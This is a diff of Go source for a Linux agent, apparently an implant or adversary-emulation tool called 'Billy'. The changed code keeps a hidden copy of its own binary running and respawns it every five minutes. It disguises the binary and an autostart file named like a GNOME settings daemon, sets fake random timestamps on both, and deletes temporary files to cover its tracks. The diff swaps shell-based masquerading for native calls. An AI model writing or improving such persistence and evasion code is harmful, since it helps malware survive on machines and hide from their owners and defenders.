@@ -1,10 +1,13 @@
 //go:build linux
-// +build linux
 
 package guardprocesses
 
 import (
+	"Billy/agent/internal/MITRE/masquerading"
 	"Billy/domain/constants"
+	"bytes"
+	"crypto/rand"
+	"encoding/binary"
 	"log/slog"
 	"os"
 	"os/exec"
@@ -20,7 +23,7 @@ func newGuardProcesses() GuardProcesses {
 }
 
 func (g *linuxGuardProcesses) BackgroundTasks() {
-	slog.Info("[*] Stage 4: Launching background tasks")
+	slog.Info("[*] Stage4: Launching background tasks")
 
 	go g.goroutine1_Watchdog()
 
@@ -55,16 +58,15 @@ func restoreBinary() {
 
 	os.MkdirAll(constants.PersistenceDir_Linux, 0700)
 	os.WriteFile(constants.HiddenPath_Linux, selfData, 0755)
-	exec.Command("touch", "-r", "/bin/ls", constants.HiddenPath_Linux).Run()
+
+	_ = masquerading.Camouflage(constants.HiddenPath_Linux)
 }
 
 func (g *linuxGuardProcesses) goroutine4_ProcessCamouflage() {
 	for {
 		time.Sleep(5 * time.Minute)
 
-		disguiseProcess()
-
-		if isProcessCamouflaged() {
+		if isCamouflagedInstanceRunning() {
 			continue
 		}
 
@@ -74,22 +76,33 @@ func (g *linuxGuardProcesses) goroutine4_ProcessCamouflage() {
 			"--fork",
 		}
 		cmd := exec.Command(constants.HiddenPath_Linux, args...)
-		cmd.Env = append(os.Environ(), "ARGV0=/usr/lib/dbus-daemon")
-		cmd.Start()
-
+		if err := cmd.Start(); err != nil {
+			continue
+		}
+		_ = cmd.Process.Release()
 	}
 }
 
-func isProcessCamouflaged() bool {
-	cmdline, _ := os.ReadFile("/proc/self/cmdline")
-	return strings.Contains(string(cmdline), "dbus-daemon")
-}
+func isCamouflagedInstanceRunning() bool {
+	entries, err := os.ReadDir("/proc")
+	if err != nil {
+		return true
+	}
 
-func disguiseProcess() {
-	cmd := exec.Command("sleep", "infinity")
-	cmd.Start()
-
-	os.Setenv("_", "/usr/lib/systemd/systemd")
+	for _, entry := range entries {
+		if !entry.IsDir() {
+			continue
+		}
+		cmdline, err := os.ReadFile(filepath.Join("/proc", entry.Name(), "cmdline"))
+		if err != nil {
+			continue
+		}
+		if bytes.Contains(cmdline, []byte(constants.HiddenPath_Linux)) &&
+			bytes.Contains(cmdline, []byte("--system")) {
+			return true
+		}
+	}
+	return false
 }
 
 func (g *linuxGuardProcesses) goroutine5_AntiForensics() {
@@ -171,7 +184,6 @@ func cleanTemporaryFiles() {
 		files, err := filepath.Glob(pattern)
 		if err == nil {
 			for _, f := range files {
-				exec.Command("shred", "-u", f).Run()
 				os.Remove(f)
 			}
 		}
@@ -179,14 +191,18 @@ func cleanTemporaryFiles() {
 }
 
 func randomizeTimestamps() {
-	now := time.Now()
+	var seed [8]byte
+	if _, err := rand.Read(seed[:]); err != nil {
+		return
+	}
+	offset := int64(binary.LittleEndian.Uint64(seed[:]) % uint64(720*time.Hour))
+	t := time.Now().Add(-time.Duration(offset))
 
-	randomTime := now.Add(-time.Duration(time.Now().UnixNano()%86400) * time.Second)
-	timeStr := randomTime.Format("200601021504.05")
-
-	exec.Command("touch", "-t", timeStr, constants.HiddenPath_Linux).Run()
+	if err := os.Chtimes(constants.HiddenPath_Linux, t, t); err != nil {
+		return
+	}
 
 	autostartFile := filepath.Join(os.Getenv("HOME"), ".config", "autostart",
 		"gnome-settings-daemon.desktop")
-	exec.Command("touch", "-t", timeStr, autostartFile).Run()
+	_ = os.Chtimes(autostartFile, t, t)
 }
